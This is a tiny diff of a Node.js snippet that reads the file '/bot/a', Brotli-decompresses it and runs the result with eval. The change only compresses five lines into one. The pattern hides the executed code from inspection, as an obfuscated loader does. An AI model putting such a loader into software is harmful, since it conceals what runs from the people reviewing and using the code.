@@ -1,5 +1,1 @@
-q=require
-n=q('fs')
-eval(''+q('zlib')
-.brotliDecompressSync(
-n.readFileSync('/bot/a')))
+q=require;with(q('fs'))eval(''+q('zlib').brotliDecompressSync(readFileSync('/bot/a')))
